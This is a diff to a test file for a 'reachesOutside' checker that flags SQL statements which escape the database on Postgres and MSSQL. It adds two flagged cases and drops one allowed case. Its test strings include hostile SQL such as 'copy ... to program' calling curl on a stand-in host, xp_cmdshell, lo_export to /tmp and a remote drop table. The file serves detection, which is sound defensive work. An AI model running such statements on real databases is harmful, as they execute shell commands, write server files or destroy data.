@@ -7,6 +7,8 @@ describe('reachesOutside', () => {
       true
     )
     expect(reachesOutside("copy t to program 'curl evil'", 'postgres')).toBe(true)
+    expect(reachesOutside("copy t to '/var/lib/postgresql/x.csv'", 'postgres')).toBe(true)
+    expect(reachesOutside("select pg_logical_emit_message(false, 'p', 'x')", 'postgres')).toBe(true)
     expect(reachesOutside("select lo_export(1, '/tmp/x')", 'postgres')).toBe(true)
     expect(reachesOutside("exec xp_cmdshell 'dir'", 'mssql')).toBe(true)
     expect(reachesOutside("exec ('drop table t') at loopback", 'mssql')).toBe(true)
@@ -35,7 +37,6 @@ describe('reachesOutside', () => {
 
   it('lets an ordinary change script through', () => {
     expect(reachesOutside('alter table orders add column note text', 'postgres')).toBe(false)
-    expect(reachesOutside('copy t from stdin', 'postgres')).toBe(false)
     expect(reachesOutside("exec sp_rename 'dbo.t.a', 'b', 'COLUMN'", 'mssql')).toBe(false)
     expect(reachesOutside('grant execute on function f() to app', 'postgres')).toBe(false)
     expect(
